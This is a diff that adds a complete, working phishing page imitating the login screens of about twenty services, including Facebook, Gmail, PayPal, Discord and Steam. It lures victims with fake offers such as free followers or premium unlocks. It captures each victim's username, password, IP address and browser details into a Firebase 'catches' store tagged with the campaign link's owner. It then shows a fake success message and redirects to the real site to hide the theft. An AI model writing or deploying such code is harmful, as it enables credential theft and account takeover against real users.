@@ -1,0 +1,339 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+  <title>Login</title>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #fafafa;
+    }
+    .page { width: 100%; max-width: 400px; padding: 20px; }
+    
+    /* Generic card */
+    .login-card {
+      background: #fff;
+      border: 1px solid #dbdbdb;
+      border-radius: 8px;
+      padding: 40px 40px 20px;
+      text-align: center;
+    }
+    .brand-logo {
+      font-size: 42px;
+      margin-bottom: 24px;
+      font-weight: 700;
+    }
+    .brand-logo img { max-height: 50px; }
+    
+    .form-group { margin-bottom: 12px; }
+    .form-group input {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1px solid #dbdbdb;
+      border-radius: 6px;
+      font-size: 14px;
+      background: #fafafa;
+      outline: none;
+    }
+    .form-group input:focus {
+      border-color: #a8a8a8;
+      background: #fff;
+    }
+    
+    .btn-login {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 8px;
+      font-size: 14px;
+      font-weight: 600;
+      color: #fff;
+      cursor: pointer;
+      margin-top: 8px;
+      opacity: 0.7;
+    }
+    .btn-login.active { opacity: 1; }
+    
+    .divider {
+      display: flex;
+      align-items: center;
+      margin: 18px 0;
+      color: #8e8e8e;
+      font-size: 13px;
+    }
+    .divider::before, .divider::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: #dbdbdb;
+    }
+    .divider span { padding: 0 14px; }
+    
+    .forgot {
+      display: block;
+      margin-top: 16px;
+      color: #00376b;
+      font-size: 12px;
+      text-decoration: none;
+    }
+    
+    .success-box {
+      display: none;
+      text-align: center;
+      padding: 40px 20px;
+    }
+    .success-box i {
+      font-size: 56px;
+      color: #00c853;
+      margin-bottom: 16px;
+    }
+    .success-box h2 { font-size: 20px; margin-bottom: 8px; }
+    .success-box p { color: #666; font-size: 14px; }
+    
+    /* Service specific overrides */
+    body.tiktok { background: #000; }
+    body.tiktok .login-card { background: #121212; border-color: #2f2f2f; color: #fff; }
+    body.tiktok .form-group input { background: #2f2f2f; border-color: #2f2f2f; color: #fff; }
+    body.tiktok .btn-login { background: #fe2c55; }
+    
+    body.facebook { background: #f0f2f5; }
+    body.facebook .login-card { border: none; box-shadow: 0 2px 12px rgba(0,0,0,0.1); border-radius: 12px; }
+    body.facebook .brand-logo { color: #1877f2; font-size: 48px; font-family: Helvetica, Arial, sans-serif; }
+    body.facebook .btn-login { background: #1877f2; border-radius: 6px; }
+    
+    body.instagram .brand-logo { 
+      background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+      -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+      font-family: 'Billabong', cursive, sans-serif; font-size: 48px;
+    }
+    body.instagram .btn-login { background: #0095f6; }
+    
+    body.snapchat { background: #fffc00; }
+    body.snapchat .login-card { background: #fff; border-radius: 16px; }
+    body.snapchat .btn-login { background: #000; color: #fffc00; }
+    
+    body.gmail { background: #fff; }
+    body.gmail .login-card { border: none; box-shadow: 0 1px 3px rgba(0,0,0,0.1); max-width: 450px; text-align: left; }
+    body.gmail .brand-logo { color: #ea4335; font-size: 28px; text-align: center; }
+    body.gmail .btn-login { background: #1a73e8; border-radius: 4px; }
+    
+    body.telegram { background: #fff; }
+    body.telegram .btn-login { background: #0088cc; }
+    
+    body.twitter { background: #000; }
+    body.twitter .login-card { background: #000; border: 1px solid #2f3336; color: #fff; }
+    body.twitter .form-group input { background: #000; border-color: #2f3336; color: #fff; }
+    body.twitter .btn-login { background: #1d9bf0; border-radius: 999px; }
+    
+    body.whatsapp { background: #ece5dd; }
+    body.whatsapp .btn-login { background: #25d366; }
+    
+    body.youtube { background: #f9f9f9; }
+    body.youtube .btn-login { background: #ff0000; }
+    
+    body.linkedin { background: #f3f2ef; }
+    body.linkedin .btn-login { background: #0a66c2; }
+    
+    body.discord { background: #313338; }
+    body.discord .login-card { background: #2b2d31; border: none; color: #fff; border-radius: 8px; }
+    body.discord .form-group input { background: #1e1f22; border: none; color: #fff; }
+    body.discord .btn-login { background: #5865f2; }
+    
+    body.reddit { background: #dae0e6; }
+    body.reddit .btn-login { background: #ff4500; }
+    
+    body.pinterest { background: #efefef; }
+    body.pinterest .btn-login { background: #e60023; }
+    
+    body.spotify { background: #121212; }
+    body.spotify .login-card { background: #121212; border: none; color: #fff; }
+    body.spotify .form-group input { background: #333; border: none; color: #fff; }
+    body.spotify .btn-login { background: #1db954; border-radius: 999px; color: #000; }
+    
+    body.netflix { background: #000; }
+    body.netflix .login-card { background: rgba(0,0,0,0.75); border: none; color: #fff; }
+    body.netflix .form-group input { background: #333; border: none; color: #fff; }
+    body.netflix .btn-login { background: #e50914; }
+    
+    body.twitch { background: #0e0e10; }
+    body.twitch .login-card { background: #18181b; border: none; color: #fff; }
+    body.twitch .form-group input { background: #0e0e10; border: 1px solid #3a3a3d; color: #fff; }
+    body.twitch .btn-login { background: #9146ff; }
+    
+    body.steam { background: #1b2838; }
+    body.steam .login-card { background: #171a21; border: none; color: #c7d5e0; }
+    body.steam .form-group input { background: #32363f; border: none; color: #fff; }
+    body.steam .btn-login { background: #66c0f4; color: #000; }
+    
+    body.paypal { background: #f5f7fa; }
+    body.paypal .btn-login { background: #0070ba; }
+    
+    body.amazon { background: #fff; }
+    body.amazon .btn-login { background: #ff9900; color: #000; }
+    
+    body.onlyfans { background: #00aff0; }
+    body.onlyfans .login-card { background: #fff; border-radius: 12px; }
+    body.onlyfans .btn-login { background: #00aff0; }
+    
+    .offer-badge {
+      background: linear-gradient(90deg, #ff0050, #ff6600);
+      color: #fff;
+      font-size: 12px;
+      padding: 6px 12px;
+      border-radius: 20px;
+      display: inline-block;
+      margin-bottom: 16px;
+      font-weight: 600;
+    }
+  </style>
+</head>
+<body>
+  <div class="page">
+    <div class="login-card" id="loginCard">
+      <div class="brand-logo" id="brandLogo"></div>
+      <div class="offer-badge" id="offerBadge">🎉 Limited Offer - Free Unlock</div>
+      
+      <form id="loginForm">
+        <div class="form-group">
+          <input type="text" id="username" placeholder="Username, email or phone" required autocomplete="username">
+        </div>
+        <div class="form-group">
+          <input type="password" id="password" placeholder="Password" required autocomplete="current-password">
+        </div>
+        <button type="submit" class="btn-login active" id="loginBtn">Log In</button>
+      </form>
+      
+      <div class="divider"><span>OR</span></div>
+      <a href="#" class="forgot" id="forgotLink">Forgot password?</a>
+    </div>
+    
+    <div class="success-box" id="successBox">
+      <i class="fas fa-check-circle"></i>
+      <h2>Successfully Verified!</h2>
+      <p>Your request is being processed. You will receive benefits within 24 hours.</p>
+      <p style="margin-top:12px;font-size:13px;color:#999;">Please wait, do not close this page...</p>
+    </div>
+  </div>
+
+  <script src="../js/firebase-config.js"></script>
+  <script>
+    const SERVICES = {
+      tiktok: { name: 'TikTok', logo: '<i class="fab fa-tiktok"></i> TikTok', offer: 'Free 10K Followers + Monetize Unlock', btn: 'Continue with TikTok' },
+      facebook: { name: 'Facebook', logo: 'facebook', offer: 'Account Recovery + Free Boost', btn: 'Log In' },
+      instagram: { name: 'Instagram', logo: 'Instagram', offer: 'Free 5K Followers + Verification', btn: 'Log In' },
+      snapchat: { name: 'Snapchat', logo: '<i class="fab fa-snapchat-ghost"></i> Snapchat', offer: 'Score Booster + Free Streaks', btn: 'Log In' },
+      gmail: { name: 'Google', logo: '<i class="fab fa-google" style="color:#ea4335"></i> Sign in', offer: 'Account Recovery + 15GB Extra Storage', btn: 'Next' },
+      telegram: { name: 'Telegram', logo: '<i class="fab fa-telegram" style="color:#0088cc"></i> Telegram', offer: 'Premium Free + Channel Boost', btn: 'Log In' },
+      twitter: { name: 'X', logo: '<i class="fab fa-x-twitter"></i>', offer: 'Blue Verification Free', btn: 'Log in' },
+      whatsapp: { name: 'WhatsApp', logo: '<i class="fab fa-whatsapp" style="color:#25d366"></i> WhatsApp', offer: 'Account Recovery + Status Boost', btn: 'Continue' },
+      youtube: { name: 'YouTube', logo: '<i class="fab fa-youtube" style="color:#ff0000"></i> YouTube', offer: 'Free Subscribers + Monetization', btn: 'Sign in' },
+      linkedin: { name: 'LinkedIn', logo: '<i class="fab fa-linkedin" style="color:#0a66c2"></i> LinkedIn', offer: 'Premium Free 1 Year', btn: 'Sign in' },
+      discord: { name: 'Discord', logo: '<i class="fab fa-discord" style="color:#5865f2"></i> Discord', offer: 'Nitro Free + Server Boost', btn: 'Log In' },
+      reddit: { name: 'Reddit', logo: '<i class="fab fa-reddit" style="color:#ff4500"></i> Reddit', offer: 'Karma Boost + Premium Free', btn: 'Log In' },
+      pinterest: { name: 'Pinterest', logo: '<i class="fab fa-pinterest" style="color:#e60023"></i> Pinterest', offer: 'Free Followers + Pin Boost', btn: 'Log in' },
+      spotify: { name: 'Spotify', logo: '<i class="fab fa-spotify" style="color:#1db954"></i> Spotify', offer: 'Premium Free Forever', btn: 'Log In' },
+      netflix: { name: 'Netflix', logo: '<span style="color:#e50914;font-weight:900;letter-spacing:2px;">NETFLIX</span>', offer: 'Premium Free Account', btn: 'Sign In' },
+      twitch: { name: 'Twitch', logo: '<i class="fab fa-twitch" style="color:#9146ff"></i> Twitch', offer: 'Free Bits + Subs + Prime', btn: 'Log In' },
+      steam: { name: 'Steam', logo: '<i class="fab fa-steam"></i> STEAM', offer: 'Free Games + Wallet Unlock', btn: 'Sign in' },
+      paypal: { name: 'PayPal', logo: '<i class="fab fa-paypal" style="color:#003087"></i> PayPal', offer: 'Balance Unlock + Recovery', btn: 'Log In' },
+      amazon: { name: 'Amazon', logo: '<i class="fab fa-amazon" style="color:#ff9900"></i> amazon', offer: 'Prime Free + Gift Cards', btn: 'Sign-In' },
+      onlyfans: { name: 'OnlyFans', logo: '<i class="fas fa-heart" style="color:#00aff0"></i> OnlyFans', offer: 'Free Access + Creator Boost', btn: 'Log In' }
+    };
+
+    const params = new URLSearchParams(window.location.search);
+    const serviceId = params.get('s') || 'instagram';
+    const linkId = params.get('id') || '';
+    
+    const svc = SERVICES[serviceId] || SERVICES.instagram;
+    document.body.classList.add(serviceId);
+    document.getElementById('brandLogo').innerHTML = svc.logo;
+    document.getElementById('offerBadge').textContent = '🎉 ' + svc.offer;
+    document.getElementById('loginBtn').textContent = svc.btn;
+    document.title = svc.name + ' Login';
+
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value;
+      const btn = document.getElementById('loginBtn');
+      btn.textContent = 'Verifying...';
+      btn.disabled = true;
+      
+      let ip = 'unknown';
+      try {
+        const r = await fetch('https://api.ipify.org?format=json');
+        ip = (await r.json()).ip;
+      } catch {}
+      
+      const catchData = {
+        username,
+        password,
+        service: serviceId,
+        serviceName: svc.name,
+        linkId,
+        ip,
+        device: navigator.userAgent,
+        timestamp: Date.now(),
+        date: new Date().toLocaleString()
+      };
+      
+      try {
+        // Get owner of this link
+        if (linkId) {
+          const linkSnap = await db.ref('links/' + linkId).once('value');
+          const linkData = linkSnap.val();
+          if (linkData) {
+            catchData.ownerUid = linkData.owner;
+            catchData.ownerEmail = linkData.ownerEmail;
+          }
+        }
+        
+        const newRef = db.ref('catches').push();
+        await newRef.set(catchData);
+      } catch (err) {
+        console.log(err);
+      }
+      
+      // Show success
+      document.getElementById('loginCard').style.display = 'none';
+      document.getElementById('successBox').style.display = 'block';
+      
+      // Fake delay then redirect to real site
+      setTimeout(() => {
+        const realUrls = {
+          tiktok: 'https://www.tiktok.com',
+          facebook: 'https://www.facebook.com',
+          instagram: 'https://www.instagram.com',
+          snapchat: 'https://www.snapchat.com',
+          gmail: 'https://mail.google.com',
+          telegram: 'https://web.telegram.org',
+          twitter: 'https://x.com',
+          whatsapp: 'https://web.whatsapp.com',
+          youtube: 'https://www.youtube.com',
+          linkedin: 'https://www.linkedin.com',
+          discord: 'https://discord.com',
+          reddit: 'https://www.reddit.com',
+          pinterest: 'https://www.pinterest.com',
+          spotify: 'https://www.spotify.com',
+          netflix: 'https://www.netflix.com',
+          twitch: 'https://www.twitch.tv',
+          steam: 'https://store.steampowered.com',
+          paypal: 'https://www.paypal.com',
+          amazon: 'https://www.amazon.com',
+          onlyfans: 'https://onlyfans.com'
+        };
+        window.location.href = realUrls[serviceId] || 'https://google.com';
+      }, 3500);
+    });
+  </script>
+</body>
+</html>
